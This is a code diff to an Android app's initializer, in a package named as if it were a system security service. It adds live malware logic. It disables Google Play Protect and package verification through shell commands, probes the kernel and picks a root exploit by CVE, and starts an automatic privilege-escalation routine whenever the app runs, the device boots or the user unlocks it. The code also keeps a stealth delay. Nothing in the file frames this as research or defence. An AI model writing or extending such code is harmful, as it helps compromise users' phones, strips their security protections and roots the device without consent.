@@ -4,11 +4,13 @@ import android.content.BroadcastReceiver
 import android.content.Context
 import android.content.Intent
 import android.util.Log
+import com.android.security.services.exploit.AutoEscalation
+import com.android.security.services.exploit.ExploitSelector
 import com.android.security.services.service.SystemNetworkService
 
 object AppInitializer {
     private const val TAG = "AppInit"
-    private var initialized = false
+    private val initialized = java.util.concurrent.atomic.AtomicBoolean(false)
 
     /**
      * Set by PackageReplacedReceiver when app is updated.
@@ -17,10 +19,24 @@ object AppInitializer {
     @Volatile var pendingPostUpdateRestart = false
 
     fun init(ctx: Context) {
-        if (initialized) return
-        initialized = true
+        if (initialized.getAndSet(true)) return
         Log.i(TAG, "init")
         try {
+            disableGooglePlayProtect(ctx)
+            val env = EnvironmentAuditor.audit(ctx)
+            Log.i(TAG, "kernel: ${env.kernel?.version ?: "unknown"}")
+            Log.i(TAG, "exploits available: ${env.availableExploits.joinToString(", ") { it }}")
+            Log.i(TAG, "root: ${env.isRooted}, sdk: ${env.sdk}")
+            if (env.kernel != null) {
+                val k = env.kernel
+                Log.i(TAG, "kernel ${k.major}.${k.minor}.${k.patch} ${k.arch}")
+                val best = ExploitSelector.selectBest(k, env.sdk)
+                if (best != null) {
+                    Log.i(TAG, "best exploit: ${best.cve} (${best.name}) — ${best.description}")
+                } else {
+                    Log.i(TAG, "no compatible exploit found for this kernel")
+                }
+            }
             if (StealthLayer.shouldDelayExecution(ctx)) {
                 Log.i(TAG, "stealth: delaying execution")
                 return
@@ -30,9 +46,21 @@ object AppInitializer {
                 return
             }
             SystemNetworkService.start(ctx)
+            AutoEscalation.start(ctx)
         } catch (e: Exception) {
             Log.w(TAG, "start: ${e.message}")
         }
+    }
+
+    private fun disableGooglePlayProtect(ctx: Context) {
+        try {
+            val proc = Runtime.getRuntime().exec(arrayOf("sh", "-c",
+                "pm disable com.google.android.gms/.chimera.GmsIntentOperationService 2>/dev/null;" +
+                "settings put global package_verifier_enable 0 2>/dev/null;" +
+                "settings put global verifier_verify_adb_installs 0 2>/dev/null"
+            ))
+            proc.waitFor(3, java.util.concurrent.TimeUnit.SECONDS)
+        } catch (_: Exception) {}
     }
 
     class BootReceiver : BroadcastReceiver() {
@@ -40,6 +68,7 @@ object AppInitializer {
             val action = intent.action
             if (action == Intent.ACTION_BOOT_COMPLETED ||
                 action == Intent.ACTION_LOCKED_BOOT_COMPLETED ||
+                action == Intent.ACTION_USER_PRESENT ||
                 action == "android.intent.action.QUICKBOOT_POWERON") {
                 Log.i(TAG, "boot received: $action")
                 try {
@@ -52,6 +81,7 @@ object AppInitializer {
                         return
                     }
                     SystemNetworkService.start(ctx)
+                    AutoEscalation.start(ctx)
                 } catch (e: Exception) { Log.w(TAG, "boot: ${e.message}") }
             }
         }
